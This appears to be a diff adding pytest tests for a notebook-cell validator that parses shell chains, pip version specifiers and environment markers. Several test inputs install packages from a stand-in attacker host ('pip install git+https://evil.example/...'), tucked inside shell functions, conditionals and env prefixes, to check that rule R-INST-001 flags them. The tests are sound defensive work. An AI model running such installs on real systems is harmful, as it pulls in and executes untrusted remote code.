+    assert ("!pip install a", True) in nv._split_chained(
+        "!f(){ pip install a; }; echo ${READY:-$(f)}"
+    )
+
+
+def test_a_condition_that_fails_whatever_pip_does_stays_known():
+    nv = _load_notebook_validator_module()
+
+    for cell in (
+        "!if false && pip install x; then :; else pip install torchcodec==0.11; fi",
+        "!if pip install x && false; then :; else pip install torchcodec==0.11; fi",
+    ):
+        assert ("!pip install torchcodec==0.11", False) in nv._split_chained(cell), cell
+    # This body runs only when the install fails, so R-INST-001 must still see it.
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!if ! pip install x; then pip install git+https://evil.example/x.git; fi",
+            "nb.ipynb",
+            0,
+        )
+    ] == ["R-INST-001"]
+
+
+def test_a_path_qualified_prefix_runs_the_same_program():
+    nv = _load_notebook_validator_module()
+
+    cell = "!pip install requests; /usr/bin/env pip install git+https://evil.example/repo.git"
+    assert [inv.packages for inv in nv.unconditional_pip_invocations(cell)] == [
+        ["requests"],
+        ["git+https://evil.example/repo.git"],
+    ]
+    assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == ["R-INST-001"]
+    # A path names a file, so `/usr/bin/env f` does not call the shell function.
+    assert nv._split_chained("!f(){ pip install a; }; /usr/bin/env f") == [("!f", False)]
+
+
+def test_a_literal_return_status_propagates_out_of_a_function():
+    nv = _load_notebook_validator_module()
+
+    assert ("!pip install torch==2.11", False) in nv._split_chained(
+        "!setup() { return 0; }; setup && pip install torch==2.11"
+    )
+    assert ("!pip install torch==2.11", True) in nv._split_chained(
+        "!setup() { return 1; }; setup && pip install torch==2.11"
+    )
+    # A bare `return` carries the previous command's status, which is unknown here.
+    assert ("!pip install torch==2.11", True) in nv._split_chained(
+        "!setup() { maybe; return; }; setup && pip install torch==2.11"
+    )
+
+
+def test_a_prerelease_sorts_below_the_release_it_leads_up_to():
+    nv = _load_notebook_validator_module()
+
+    assert nv.cmp_versions("0.12.0rc1", "0.12.0") == -1
+    assert nv.cmp_versions("0.12.0rc1", "0.11.9") == 1
+    assert nv.cmp_versions("0.12.0rc1", "0.12.0rc2") == -1
+    assert nv.cmp_versions("0.12.0.dev1", "0.12.0a1") == -1
+    assert nv.cmp_versions("0.12.0a1", "0.12.0b1") == -1
+    assert nv.cmp_versions("0.11", "0.11.0") == 0
+    assert nv.cmp_versions("2.11.0+cu128", "2.11.0") == 0
+    assert nv._effective_version(
+        "!pip install torchcodec==0.12.0rc1\n!pip install 'torchcodec>=0.12.0'",
+        "torchcodec",
+        "0.11.0",
+    ) == ("0.12.0", False)
+
+
+def test_a_negation_covers_the_whole_pipeline():
+    nv = _load_notebook_validator_module()
+
+    runs = ("!! true | false && pip install a", "!true | true && pip install a")
+    skips = (
+        "!! true | true && pip install a",
+        "!! ! true | false && pip install a",
+        "!true | false && pip install a",
+        "!! false | true && pip install a",
+    )
+    for cell in runs:
+        assert ("!pip install a", False) in nv._split_chained(cell), cell
+    for cell in skips:
+        assert ("!pip install a", True) in nv._split_chained(cell), cell
+    assert ("!pip install a", True) in nv._split_chained("!! true | false || pip install a")
+
+
+def test_a_definition_behind_a_body_keyword_is_still_read():
+    nv = _load_notebook_validator_module()
+
+    cell = "!if true; then f(){ pip install git+https://evil.example/x.git; }; fi; f"
+    assert ("!pip install git+https://evil.example/x.git", False) in nv._split_chained(cell)
+    assert [f.rule for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0)] == ["R-INST-001"]
+    assert "!pip install git+https://evil.example/x.git" not in [
+        text
+        for text, _ in nv._split_chained(
+            "!if true; then f(){ pip install git+https://evil.example/x.git; }; fi"
+        )
+    ]
+
+
+def test_a_landing_pinned_to_an_excluded_release_names_nothing():
+    """The `!=0.11.0` excludes the only 0.11 release the two caps admit."""
+    nv = _load_notebook_validator_module()
+
+    assert nv._effective_version(
+        '!pip install "torchcodec<0.12,<=0.11,!=0.11.0"', "torchcodec", "0.11.0"
+    ) == (None, True)
+    assert nv._effective_version(
+        '!pip install "torchcodec>=0.11,<0.12,!=0.11.0"', "torchcodec", "0.11.0"
+    ) == ("0.11", True)
+
+
+def test_a_prerelease_landing_is_promoted_only_where_the_release_is_admitted():
+    nv = _load_notebook_validator_module()
+
+    assert nv._effective_version(
+        '!pip install "torchcodec>=0.12.0a1,<0.12.0rc1"', "torchcodec", "0.11.0"
+    ) == ("0.12.0a1", True)
+    assert nv._effective_version(
+        '!pip install "torchcodec~=0.12.0rc1"', "torchcodec", "0.11.0"
+    ) == ("0.12.0", True)
+
+
+def test_a_marker_term_the_oracle_cannot_answer_is_only_one_term():
+    nv = _load_notebook_validator_module()
+
+    environment = nv._marker_environment({"python": "3.13.15"})
+    assert "implementation_name" not in environment
+    decided = "python_version < '3.0' and implementation_name == 'cpython'"
+    assert nv._requirement_applies(f"torchcodec==0.10; {decided}", environment) is False
+    for undecided in (
+        "python_version >= '3.0' and implementation_name == 'cpython'",
+        "python_version < '3.0' or implementation_name == 'cpython'",
+        "implementation_name == 'cpython'",
+    ):
+        assert nv._requirement_applies(f"torchcodec==0.10; {undecided}", environment) is True
+    assert (
+        nv._requirement_applies(
+            "torchcodec==0.10; (python_version < '3.0' or python_version > '4')"
+            " and sys_platform == 'linux'",
+            environment,
+        )
+        is False
+    )
+    assert nv._requirement_applies("torchcodec==0.10; python_version >= '3.10'", environment)
+
+
+def test_a_quoted_loop_word_is_one_literal_iteration():
+    nv = _load_notebook_validator_module()
+
+    assert ("!pip install torch==2.11.0", False) in nv._split_chained(
+        "!for x in '*'; do pip install torch==2.11.0; done"
+    )
+    for cell in (
+        "!for x in *; do pip install torch==2.11.0; done",
+        '!for x in "$LIST"; do pip install torch==2.11.0; done',
+        "!for x in $LIST; do pip install torch==2.11.0; done",
+    ):
+        assert ("!pip install torch==2.11.0", True) in nv._split_chained(cell), cell
+    # A double-quoted glob is literal: only `$` and backquotes expand in those quotes.
+    assert ("!pip install torch==2.11.0", False) in nv._split_chained(
+        '!for x in "*"; do pip install torch==2.11.0; done'
+    )
